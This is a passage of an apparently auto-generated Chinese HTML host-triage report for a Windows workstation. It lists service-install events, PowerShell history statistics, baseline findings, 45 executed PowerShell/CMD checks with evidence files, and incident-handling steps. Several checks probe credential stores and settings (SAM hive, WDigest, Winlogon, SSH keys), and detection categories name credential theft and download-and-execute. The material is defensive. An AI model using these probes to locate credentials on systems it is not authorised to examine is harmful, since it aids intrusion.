+2026-12-16 16:59:35  Service=TSSysKit  Start=系统启动  Account=  Image=D:\xiaomiSoftstore\tencentGuanjia\QQPCMgr\17.8.27803.206\TSSysKit64_EV.sys
+2026-12-16 16:58:00  Service=KslD  Start=按需启动  Account=  Image=system32\drivers\wd\KslD.sys
+2026-12-14 08:46:05  Service=UUYCInput Mouse Filter Service  Start=按需启动  Account=  Image=\SystemRoot\System32\DriverStore\FileRepository\uuycinputmf.inf_amd64_37e3d84e4c55fddc\uuycinputmf.sys
+2026-12-14 08:46:01  Service=UUYCInput HID Service  Start=按需启动  Account=  Image=\SystemRoot\System32\DriverStore\FileRepository\uuycinput.inf_amd64_97bbcd9c54d34fc0\uuycinput.sys
+2026-12-12 23:08:14  Service=UUYCInput Mouse Filter Service  Start=按需启动  Account=  Image=\SystemRoot\System32\DriverStore\FileRepository\uuycinputmf.inf_amd64_37e3d84e4c55fddc\uuycinputmf.sys
+2026-12-12 23:08:10  Service=UUYCInput HID Service  Start=按需启动  Account=  Image=\SystemRoot\System32\DriverStore\FileRepository\uuycinput.inf_amd64_97bbcd9c54d34fc0\uuycinput.sys</pre>
+          <div class="advice"><div class="f-label">处置建议 / ADVICE</div><p>核实是否为授权软件安装/系统更新；若出现陌生服务名或路径，请立即按高危项流程检查其二进制文件与启动配置。</p></div>
+        </div></article>
+      <article class="finding sev-INFO" id="f-LOG-002" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">LOG-002</span>
+          <span class="f-title">PowerShell 脚本块日志检查完成（共 380 条，未命中可疑特征）</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>检索到 4104 事件 380 条，未命中下载执行/编码/凭据窃取等特征。</pre>
+        </div></article>
+      <article class="finding sev-INFO" id="f-LOG-003" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">LOG-003</span>
+          <span class="f-title">PowerShell 命令历史检查概况（1 个文件 / 3010 条命令）</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>[C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt]  行数=3010  修改时间=2026-12-16 16:49:54
+
+--- Win+R 运行历史（RunMRU，共 4 条）---
+a = cmd
+b = %APPDATA%\Cursor\User
+c = printui.exe /s
+d = services.msc
+
+--- 命令历史命中：痕迹清理（0 条）---
+
+
+命中统计：痕迹清理=0；凭据访问=0；下载执行=22；编码执行=1；权限维持=0；扫描与横向=0</pre>
+        </div></article>
+      <div class="mod-empty-filter" style="display:none">当前筛选条件下该模块暂无匹配项。</div>
+    </div></section>
+  <section class="module" id="mod-BAS">
+    <div class="module-head">
+      <span class="mod-chip">BAS</span>
+      <h3>安全基线与防护</h3>
+      <span class="mod-sub">本模块共 3 条发现项</span>
+      <div class="mod-badges">
+        <span class="mini i">提示 3</span>
+      </div>
+    </div><div class="mod-body">
+      <article class="finding sev-INFO" id="f-BAS-001" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">BAS-001</span>
+          <span class="f-title">终端防护状态摘要</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>AntivirusEnabled=True  RealTimeProtectionEnabled=True  Signature=1.467.32.0  LastUpdated=12/17/2026 02:42:30</pre>
+        </div></article>
+      <article class="finding sev-INFO" id="f-BAS-002" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">BAS-002</span>
+          <span class="f-title">本地账户锁定与审核策略摘要</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>强制用户在时间到期之后多久必须注销?:     从不
+密码最短使用期限(天):                    0
+密码最长使用期限(天):                    90
+密码长度最小值:                          8
+保持的密码历史记录长度:                  2
+锁定阈值:                                10
+锁定持续时间(分):                        10
+锁定观测窗口(分):                        10
+计算机角色:                              WORKSTATION
+命令成功完成。</pre>
+        </div></article>
+      <article class="finding sev-INFO" id="f-BAS-003" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">BAS-003</span>
+          <span class="f-title">系统补丁与时间同步概况</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>最近补丁：KB5135565（2026-12-11）；补丁记录数：5；wuauserv：Stopped
+当前时间：2026-12-17 11:18:16  时区：China Standard Time</pre>
+        </div></article>
+      <div class="mod-empty-filter" style="display:none">当前筛选条件下该模块暂无匹配项。</div>
+    </div></section>
+  <h2 class="sec" id="sec-checks">三、已执行的排查命令清单<span class="en">Executed Checks</span></h2>
+  <div class="tbl-wrap"><div class="chead">共 45 项检查：已执行 42 项，跳过 3 项（跳过原因见状态列）</div>
+    <table class="tbl"><thead><tr><th style="width:80px">编号</th><th style="width:80px">模块</th><th style="width:210px">检查项</th><th>执行命令（PowerShell / CMD）</th><th style="width:110px">状态</th></tr></thead><tbody>
+      <tr><td class="mono">SYS-01</td><td>SYS</td><td>主机名、操作系统版本与当前用户信息</td><td class="mono">Get-CimInstance Win32_OperatingSystem,Win32_ComputerSystem; whoami /all</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">SYS-02</td><td>SYS</td><td>磁盘使用率、内存与硬件资源概况</td><td class="mono">Get-CimInstance Win32_LogicalDisk; Get-CimInstance Win32_OperatingSystem; Get-CimInstance Win32_Processor</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">SYS-03</td><td>SYS</td><td>虚拟化、容器与云主机环境识别</td><td class="mono">Get-CimInstance Win32_ComputerSystem; Get-Service *docker*,*vmcompute*,*LxssManager*; Get-Process *docker*,*vmmem*,*wsl*</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">ACC-01</td><td>ACC</td><td>本地账号清单、隐藏账号与管理员组成员检查</td><td class="mono">Get-LocalUser; Get-LocalGroup -SID S-1-5-32-544; Get-LocalGroupMember -Group Administrators</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">ACC-02</td><td>ACC</td><td>空口令、口令必需项与本地口令策略检查</td><td class="mono">Get-LocalUser; net accounts</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">ACC-03</td><td>ACC</td><td>本地账号数据库（SAM/SECURITY）与口令更新时间检查</td><td class="mono">Get-Item C:\Windows\System32\config\SAM,SYSTEM,SECURITY; Get-LocalUser | Select PasswordLastSet</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">ACC-04</td><td>ACC</td><td>特权组成员、UAC 与本地安全选项检查</td><td class="mono">Get-LocalGroupMember (Administrators, Backup Operators, Remote Desktop Users); Get-ItemProperty HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">ACC-05</td><td>ACC</td><td>凭据缓存与认证安全配置检查（WDigest / 自动登录 / 匿名访问）</td><td class="mono">Get-ItemProperty HKLM:\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest; Get-ItemProperty &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon&quot;; Get-ItemProperty HKLM:\SYSTEM\CurrentControlSet\Control\Lsa</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">ACC-06</td><td>ACC</td><td>远程桌面（RDP）与 SSH 授权公钥检查</td><td class="mono">Get-ItemProperty &quot;HKLM:\SYSTEM\CurrentControlSet\Control\Terminal Server&quot; / WinStations\RDP-Tcp; Get-ChildItem C:\ProgramData\ssh\*.pub,*authorized_keys; Get-Content *\.ssh\authorized_keys</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">ACC-07</td><td>ACC</td><td>当前登录会话与账号登录活动检查</td><td class="mono">query user; quser; Get-CimInstance Win32_NetworkLoginProfile; Get-LocalUser | Select Name,LastLogon,PasswordLastSet</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">ACC-08</td><td>ACC</td><td>SMB 共享、会话与匿名访问配置检查</td><td class="mono">Get-SmbShare; Get-SmbSession; Get-SmbConnection; Get-ItemProperty HKLM:\SYSTEM\CurrentControlSet\Services\LanmanServer\Parameters</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">PRO-01</td><td>PRO</td><td>进程快照采集与资源占用 TOP 进程</td><td class="mono">Get-CimInstance Win32_Process | Select ProcessId,ParentProcessId,Name,ExecutablePath,CommandLine; Get-Process | Sort CPU -Descending</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">PRO-02</td><td>PRO</td><td>可疑进程命令行特征匹配（编码执行 / 下载执行 / 凭据窃取 / 挖矿）</td><td class="mono">Get-CimInstance Win32_Process | Where-Object { $_.CommandLine -match &quot;&lt;可疑特征正则&gt;&quot; } | Select ProcessId,Name,CommandLine</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">PRO-03</td><td>PRO</td><td>进程可执行路径异常、系统进程名伪装与数字签名检查</td><td class="mono">Get-CimInstance Win32_Process | Select ProcessId,Name,ExecutablePath; Get-AuthenticodeSignature &lt;Path&gt;</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">PRO-04</td><td>PRO</td><td>DLL 注入与自动加载项检查（AppInit_DLLs / AppCertDlls / SafeDllSearchMode）</td><td class="mono">Get-ItemProperty &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows&quot;; Get-ItemProperty &quot;HKLM:\SOFTWARE\WOW6432Node\Microsoft\Windows NT\CurrentVersion\Windows&quot;; Get-ItemProperty &quot;HKLM:\SYSTEM\CurrentControlSet\Control\Session Manager\AppCertDlls&quot;</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">PRO-05</td><td>PRO</td><td>内核驱动异常检查（黑名单驱动 / 无签名 / 非标准路径）</td><td class="mono">Get-CimInstance Win32_SystemDriver | Where State=Running; Get-AuthenticodeSignature C:\Windows\System32\drivers\*.sys</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">PRO-06</td><td>PRO</td><td>系统引导、恢复环境与内核关键参数检查（bcdedit / BootExecute）</td><td class="mono">bcdedit /enum {current}; Get-ItemProperty &quot;HKLM:\SYSTEM\CurrentControlSet\Control\Session Manager&quot; BootExecute</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">NET-01</td><td>NET</td><td>监听端口与所属进程检查</td><td class="mono">Get-NetTCPConnection -State Listen; Get-NetUDPEndpoint; Get-Process -Id &lt;OwningProcess&gt;</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">NET-02</td><td>NET</td><td>已建立网络连接与公网外联分析</td><td class="mono">Get-NetTCPConnection -State Established; Get-Process -Id &lt;OwningProcess&gt;; netstat -ano</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">NET-03</td><td>NET</td><td>hosts 文件、系统代理、DNS 与路由配置检查</td><td class="mono">Get-Content C:\Windows\System32\drivers\etc\hosts; Get-ItemProperty HKCU:\...\Internet Settings; netsh winhttp show proxy; Get-DnsClientServerAddress; route print</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">NET-04</td><td>NET</td><td>Windows 防火墙状态与端口转发（portproxy）规则检查</td><td class="mono">Get-NetFirewallProfile; netsh interface portproxy show all; netsh advfirewall show allprofiles state</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">PER-01</td><td>PER</td><td>计划任务检查（可疑命令、非标准路径、近期注册）</td><td class="mono">Get-ScheduledTask; Export-ScheduledTask; Get-ScheduledTaskInfo</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">PER-02</td><td>PER</td><td>自动启动服务检查（可疑 BinaryPathName、解释器路径、近期变更）</td><td class="mono">Get-CimInstance Win32_Service | Where StartMode=&quot;Auto&quot;; Get-Item &lt;ImagePath&gt;</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">PER-03</td><td>PER</td><td>注册表 Run/RunOnce 等启动项检查</td><td class="mono">Get-ItemProperty HKLM:\...\Run,RunOnce; HKCU:\...\Run,RunOnce; Wow6432Node; Policies\Explorer\Run; Windows NT\CurrentVersion\Windows(load,run)</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">PER-04</td><td>PER</td><td>启动文件夹与 Winlogon 登录脚本检查</td><td class="mono">Get-ChildItem &quot;Start Menu\Programs\StartUp&quot;; Get-ItemProperty &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon&quot; (Shell/Userinit/Notify)</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">PER-05</td><td>PER</td><td>PowerShell 配置文件与登录脚本环境变量检查</td><td class="mono">$PROFILE; Get-ChildItem C:\Users\*\Documents\WindowsPowerShell\*.ps1,Documents\PowerShell\*.ps1; Get-ItemProperty HKCU:\Environment UserInitMprLogonScript</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">PER-06</td><td>PER</td><td>WMI 永久事件订阅与其他启动项检查</td><td class="mono">Get-WmiObject -Namespace root\Subscription -Class __EventFilter,CommandLineEventConsumer,ActiveScriptEventConsumer,__FilterToConsumerBinding; Get-ChildItem Winlogon\Notify</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">FILE-01</td><td>FILE</td><td>关键系统目录与公共目录近期变更文件扫描</td><td class="mono">Get-ChildItem C:\Windows\System32,C:\Windows\System32\drivers,C:\Windows\SysWOW64,C:\Users\Public,Startup -File | Where LastWriteTime -ge (Get-Date).AddDays(-7)</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">FILE-02</td><td>FILE</td><td>系统关键目录可执行文件数字签名完整性校验</td><td class="mono">Get-ChildItem C:\Windows\System32\*.exe | Get-AuthenticodeSignature | Where Status -ne Valid</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">FILE-03</td><td>FILE</td><td>临时/公共目录可执行文件与可疑脚本样本检查</td><td class="mono">Get-ChildItem C:\Windows\Temp,$env:TEMP,C:\Users\Public,C:\Users\*\Downloads -Recurse -Include *.exe,*.dll,*.ps1,*.bat,*.cmd,*.vbs,*.js,*.hta</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">FILE-04</td><td>FILE</td><td>隐藏/系统属性文件与异常命名检查</td><td class="mono">Get-ChildItem C:\,C:\Windows,C:\Windows\Temp,$env:TEMP,C:\Users\Public -Force -File | Where Attributes -match &quot;Hidden|System&quot;</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">FILE-05</td><td>FILE</td><td>关键系统目录与敏感文件 ACL 权限过宽检查</td><td class="mono">Get-Acl C:\Windows,C:\Windows\System32,C:\Windows\System32\config\SAM,hosts | Select Access; ($_.Access | ForEach SID/FileSystemRights)</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">FILE-06</td><td>FILE</td><td>Web 目录 Webshell 特征与敏感脚本扫描</td><td class="mono">Get-Content applicationHost.config 提取 physicalPath; Get-ChildItem &lt;Web根&gt; -Recurse -Include *.aspx,*.ashx,*.php,*.jsp,*.asp | Select-String 高危特征</td><td><span class="chip skip">跳过：未发现 Web 根目录（如使用自定义路径，可通过 -WebRoot &quot;D:\wwwroot;E:\site&quot; 指定）</span></td></tr>
+      <tr><td class="mono">FILE-07</td><td>FILE</td><td>NTFS 备用数据流（ADS）隐藏数据检查</td><td class="mono">Get-Item &lt;文件&gt; -Stream * | Where Stream -notin :$DATA,Zone.Identifier</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">RTK-01</td><td>RTK</td><td>映像劫持（IFEO Debugger / SilentProcessExit）检查</td><td class="mono">Get-ChildItem &quot;HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options&quot; -Recurse | Get-ItemProperty Debugger; Get-ChildItem WOW6432Node</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">RTK-02</td><td>RTK</td><td>隐藏进程检测（tasklist 与 WMI/CIM 进程列表交叉比对）</td><td class="mono">tasklist /fo csv /nh; Get-CimInstance Win32_Process | Select ProcessId; Get-Process | Select Id</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">RTK-03</td><td>RTK</td><td>常见 Rootkit 驱动文件与内核痕迹检查</td><td class="mono">driverquery /v; Get-ChildItem C:\Windows\System32\drivers -Force | Where Name -match &quot;&lt;rootkit特征&gt;&quot;</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">LOG-01</td><td>LOG</td><td>安全日志/系统日志可用性与日志清除事件检查（1102 / 104）</td><td class="mono">Get-WinEvent -FilterHashtable @{LogName=&quot;Security&quot;;Id=1102}; Get-WinEvent -FilterHashtable @{LogName=&quot;System&quot;;Id=104}; Get-WinEvent -ListLog Security</td><td><span class="chip skip">跳过：需要管理员权限（请右键以管理员身份运行）</span></td></tr>
+      <tr><td class="mono">LOG-02</td><td>LOG</td><td>安全日志登录与账号变更事件分析（4624 / 4625 / 4720 / 4732 等）</td><td class="mono">Get-WinEvent -FilterHashtable @{LogName=&quot;Security&quot;;Id=4624,4625,4720,4722,4724,4726,4728,4732,4756;StartTime=(Get-Date).AddDays(-7)}</td><td><span class="chip skip">跳过：需要管理员权限（请右键以管理员身份运行）</span></td></tr>
+      <tr><td class="mono">LOG-03</td><td>LOG</td><td>服务安装事件（7045）、计划任务事件与 PowerShell 脚本块日志检查</td><td class="mono">Get-WinEvent System 7045; Get-WinEvent TaskScheduler 106; Get-WinEvent &quot;Microsoft-Windows-PowerShell/Operational&quot; 4104</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">LOG-04</td><td>LOG</td><td>PowerShell 命令历史与 Win+R 运行历史检查</td><td class="mono">Get-Content C:\Users\*\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt; Get-ItemProperty HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">BAS-01</td><td>BAS</td><td>杀毒/EDR 防护状态与 Defender 排除项检查</td><td class="mono">Get-MpComputerStatus; Get-MpPreference; Get-CimInstance -Namespace root/SecurityCenter2 AntiVirusProduct</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">BAS-02</td><td>BAS</td><td>SMB 协议与远程管理服务安全基线检查</td><td class="mono">Get-SmbServerConfiguration; Get-Service RemoteRegistry,Telnet,WinRM,TlntSvr</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">BAS-03</td><td>BAS</td><td>账户锁定策略与审核策略配置检查</td><td class="mono">net accounts; auditpol /get /category:*</td><td><span class="chip ok">已执行</span></td></tr>
+      <tr><td class="mono">BAS-04</td><td>BAS</td><td>系统补丁更新、Windows Update 服务与时间同步检查</td><td class="mono">Get-HotFix; Get-Service wuauserv; w32tm /query /status</td><td><span class="chip ok">已执行</span></td></tr>
+    </tbody></table></div>
+  <h2 class="sec" id="sec-evidence">四、原始证据索引<span class="en">Evidence Index</span></h2>
+  <div class="tbl-wrap"><div class="chead">原始证据保存在输出目录的 evidence 子目录中，完整命令输出以文件为准。</div>
+    <table class="tbl"><thead><tr><th style="width:240px">证据文件</th><th style="width:90px">大小</th><th>采集命令 / 说明</th></tr></thead><tbody>
+      <tr><td class="mono">01_sys_info.txt</td><td class="mono">4.3 KB</td><td class="mono">Get-CimInstance Win32_OperatingSystem; Get-CimInstance Win32_ComputerSystem; whoami /all</td></tr>
+      <tr><td class="mono">01_sys_disk.txt</td><td class="mono">873 B</td><td class="mono">Get-CimInstance Win32_LogicalDisk; Get-CimInstance Win32_OperatingSystem; Get-CimInstance Win32_Processor</td></tr>
+      <tr><td class="mono">01_sys_runtime.txt</td><td class="mono">600 B</td><td class="mono">Get-CimInstance Win32_ComputerSystem; Get-Service; Get-Process; Get-ChildItem Env:</td></tr>
+      <tr><td class="mono">02_acc_users.txt</td><td class="mono">1.6 KB</td><td class="mono">Get-LocalUser; Get-LocalGroup -SID S-1-5-32-544; Get-LocalGroupMember</td></tr>
+      <tr><td class="mono">02_acc_password.txt</td><td class="mono">1.3 KB</td><td class="mono">Get-LocalUser; net accounts</td></tr>
+      <tr><td class="mono">02_acc_sam_recent.txt</td><td class="mono">714 B</td><td class="mono">Get-Item C:\Windows\System32\config\SAM,SECURITY,SYSTEM; Get-LocalUser</td></tr>
+      <tr><td class="mono">02_acc_priv.txt</td><td class="mono">622 B</td><td class="mono">Get-LocalGroupMember; Get-ItemProperty HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System</td></tr>
+      <tr><td class="mono">02_acc_credential.txt</td><td class="mono">560 B</td><td class="mono">Get-ItemProperty HKLM:\...\WDigest,Winlogon,Lsa</td></tr>
+      <tr><td class="mono">02_acc_rdp_ssh.txt</td><td class="mono">640 B</td><td class="mono">Get-ItemProperty Terminal Server; Get-ChildItem authorized_keys</td></tr>
+      <tr><td class="mono">02_acc_logon.txt</td><td class="mono">1015 B</td><td class="mono">query user; Get-CimInstance Win32_NetworkLoginProfile; Get-LocalUser</td></tr>
+      <tr><td class="mono">02_acc_smb.txt</td><td class="mono">1.1 KB</td><td class="mono">Get-SmbShare; Get-SmbSession; Get-SmbConnection; Get-ItemProperty LanmanServer\Parameters</td></tr>
+      <tr><td class="mono">03_proc_snapshot.txt</td><td class="mono">78.7 KB</td><td class="mono">Get-CimInstance Win32_Process; Get-Process</td></tr>
+      <tr><td class="mono">03_proc_susp_cmd.txt</td><td class="mono">400 B</td><td class="mono">Get-CimInstance Win32_Process | Where CommandLine -match 可疑特征</td></tr>
+      <tr><td class="mono">03_proc_path_sig.txt</td><td class="mono">9.9 KB</td><td class="mono">Get-CimInstance Win32_Process; Get-AuthenticodeSignature</td></tr>
+      <tr><td class="mono">03_proc_dll.txt</td><td class="mono">455 B</td><td class="mono">Get-ItemProperty AppInit_DLLs, AppCertDlls, SafeDllSearchMode</td></tr>
+      <tr><td class="mono">03_proc_drivers.txt</td><td class="mono">24.7 KB</td><td class="mono">Get-CimInstance Win32_SystemDriver; Get-AuthenticodeSignature drivers</td></tr>
+      <tr><td class="mono">03_proc_boot.txt</td><td class="mono">464 B</td><td class="mono">bcdedit /enum {current}; Get-ItemProperty Session Manager</td></tr>
+      <tr><td class="mono">04_net_listen.txt</td><td class="mono">8.6 KB</td><td class="mono">Get-NetTCPConnection -State Listen; Get-NetUDPEndpoint; Get-Process</td></tr>
+      <tr><td class="mono">04_net_conn.txt</td><td class="mono">30.2 KB</td><td class="mono">Get-NetTCPConnection -State Established; Get-Process;</td></tr>
+      <tr><td class="mono">04_net_hosts_dns.txt</td><td class="mono">5.6 KB</td><td class="mono">Get-Content hosts; Get-ItemProperty Internet Settings; netsh winhttp show proxy; Get-DnsClientServerAddress; route print</td></tr>
+      <tr><td class="mono">04_net_firewall.txt</td><td class="mono">1.3 KB</td><td class="mono">Get-NetFirewallProfile; netsh interface portproxy show all; netsh advfirewall show allprofiles state</td></tr>
+      <tr><td class="mono">05_per_schtasks.txt</td><td class="mono">3.5 KB</td><td class="mono">Get-ScheduledTask; Export-ScheduledTask</td></tr>
+      <tr><td class="mono">05_per_services.txt</td><td class="mono">7.5 KB</td><td class="mono">Get-CimInstance Win32_Service; Get-Item ImagePath</td></tr>
+      <tr><td class="mono">05_per_reg_run.txt</td><td class="mono">2.1 KB</td><td class="mono">Get-ItemProperty Run/RunOnce/Wow6432Node/Policies Run</td></tr>
+      <tr><td class="mono">05_per_startup_winlogon.txt</td><td class="mono">461 B</td><td class="mono">Get-ChildItem Startup; Get-ItemProperty Winlogon</td></tr>
+      <tr><td class="mono">05_per_ps_profile.txt</td><td class="mono">414 B</td><td class="mono">Get-ChildItem *.ps1 profile; Get-ItemProperty HKCU:\Environment</td></tr>
+      <tr><td class="mono">05_per_wmi.txt</td><td class="mono">575 B</td><td class="mono">Get-WmiObject -Namespace root\Subscription __EventFilter,CommandLineEventConsumer,ActiveScriptEventConsumer,__FilterToConsumerBinding</td></tr>
+      <tr><td class="mono">06_file_recent.txt</td><td class="mono">18.0 KB</td><td class="mono">Get-ChildItem 关键目录 -File | Where LastWriteTime -ge 截止时间</td></tr>
+      <tr><td class="mono">06_file_sig_sys32.txt</td><td class="mono">833 B</td><td class="mono">Get-ChildItem System32\*.exe | Get-AuthenticodeSignature</td></tr>
+      <tr><td class="mono">06_file_tmp.txt</td><td class="mono">5.6 KB</td><td class="mono">Get-ChildItem Temp,Users\Public,Downloads -Recurse -Include exe,ps1,bat,vbs,js,hta; Get-AuthenticodeSignature</td></tr>
+      <tr><td class="mono">06_file_hidden.txt</td><td class="mono">441 B</td><td class="mono">Get-ChildItem C:\,Windows,Temp,Public -Force -File | Where Attributes Hidden/System</td></tr>
+      <tr><td class="mono">06_file_acl.txt</td><td class="mono">440 B</td><td class="mono">Get-Acl 关键路径 | 遍历 Access 规则（Everyone/Users/Authenticated Users 写权限）</td></tr>
+      <tr><td class="mono">06_file_ads.txt</td><td class="mono">519 B</td><td class="mono">Get-Item &lt;文件&gt; -Stream * | 过滤 :$DATA 与 Zone.Identifier</td></tr>
+      <tr><td class="mono">07_rtk_ifeo.txt</td><td class="mono">399 B</td><td class="mono">Get-ChildItem IFEO | Get-ItemProperty Debugger; SilentProcessExit\MonitorProcess</td></tr>
+      <tr><td class="mono">07_rtk_hidden_proc.txt</td><td class="mono">623 B</td><td class="mono">tasklist /fo csv /nh; Get-CimInstance Win32_Process; Get-Process; 两次采样比对</td></tr>
+      <tr><td class="mono">07_rtk_drivers_files.txt</td><td class="mono">14.9 KB</td><td class="mono">driverquery /v; Get-ChildItem System32\drivers -Force | Where Name -match rootkit 特征</td></tr>
+      <tr><td class="mono">08_log_events.txt</td><td class="mono">3.7 KB</td><td class="mono">Get-WinEvent System 7045; TaskScheduler 106; PowerShell Operational 4104</td></tr>
+      <tr><td class="mono">08_log_history.txt</td><td class="mono">6.8 KB</td><td class="mono">Get-Content PSReadLine\ConsoleHost_history.txt; Get-ItemProperty HKCU:\...\Explorer\RunMRU</td></tr>
+      <tr><td class="mono">09_bas_defender.txt</td><td class="mono">1.0 KB</td><td class="mono">Get-MpComputerStatus; Get-MpPreference; Get-CimInstance SecurityCenter2 AntiVirusProduct</td></tr>
+      <tr><td class="mono">09_bas_smb_services.txt</td><td class="mono">755 B</td><td class="mono">Get-SmbServerConfiguration; Get-Service RemoteRegistry,Telnet,WinRM,sshd</td></tr>
+      <tr><td class="mono">09_bas_policy.txt</td><td class="mono">912 B</td><td class="mono">net accounts; auditpol /get /category:*</td></tr>
+      <tr><td class="mono">09_bas_patch_time.txt</td><td class="mono">770 B</td><td class="mono">Get-HotFix; Get-Service wuauserv; w32tm /query /status</td></tr>
+    </tbody></table></div>
+  <h2 class="sec" id="sec-guide">五、风险等级说明与处置流程<span class="en">Guidance</span></h2>
+  <div class="card guide">
+    <h4>风险等级定义</h4>
+    <table class="tbl"><thead><tr><th style="width:90px">等级</th><th style="width:300px">含义</th><th>建议动作</th></tr></thead><tbody>
+      <tr><td><span class="badge b-high">高危</span></td><td>高度疑似已被入侵，或存在可被直接利用的严重缺陷（如 Webshell、后门账号、恶意服务/计划任务、内存凭据明文缓存）。</td><td>立即逐项核实，保留证据，必要时隔离主机/断网；按应急响应流程处置并上报。</td></tr>
+      <tr><td><span class="badge b-med">中危</span></td><td>存在可疑迹象或不安全配置，需人工确认是否为攻击行为（如近期变更的启动项、可疑外联、临时目录可执行文件、异常共享）。</td><td>尽快（当日）人工复核，确认后修复或清除；无法确认时升级研判。</td></tr>
+      <tr><td><span class="badge b-low">低危</span></td><td>未直接导致入侵的安全加固项或信息暴露（如弱配置、登录失败记录、基线缺失）。</td><td>纳入加固计划，在业务窗口期整改。</td></tr>
+      <tr><td><span class="badge b-info">提示</span></td><td>客观信息与排查线索（如账号清单、监听端口、成功登录统计、扫描未命中）。</td><td>知悉并留存，用于后续比对与溯源。</td></tr>
+    </tbody></table>
+    <h4>高危项标准处置流程</h4><ol>
+      <li><b>确认与止损：</b>核实发现项真实性（进程、文件、账号、网络连接是否相互印证）；确认遭受攻击后，按授权对主机进行网络隔离（勿直接关机/重启，避免内存证据丢失）。</li>
+      <li><b>固定证据：</b>保留本报告与 evidence 目录；对可疑进程记录 <code>Get-CimInstance Win32_Process</code>、<code>Get-NetTCPConnection -OwningProcess &lt;PID&gt;</code>、进程命令行，必要时使用可信工具做内存镜像；对可疑文件计算 SHA256（<code>Get-FileHash</code>）并备份，勿直接覆盖或删除。</li>
+      <li><b>清除与恢复：</b>终止恶意进程、隔离并删除 Webshell 与恶意文件；禁用/删除异常本地账号与公钥；清理恶意计划任务（<code>Unregister-ScheduledTask</code>）、服务（<code>sc.exe delete</code>）、注册表启动项与 WMI 事件订阅；修补被利用的漏洞（如 Web 漏洞、弱口令、暴露的 RDP/SMB）。</li>
+      <li><b>加固与复测：</b>修改相关口令（含复用口令）、收敛防火墙与暴露面、关闭不必要的 RDP/SMB/WinRM 等远程管理接口；使用本工具重新排查确认无残留。</li>
+      <li><b>上报与总结：</b>按演习/应急要求上报时间线、影响范围、处置过程与整改措施，并将样本与 IOC 提交情报分析。</li>
+    </ol>
+    <h4>使用声明</h4>
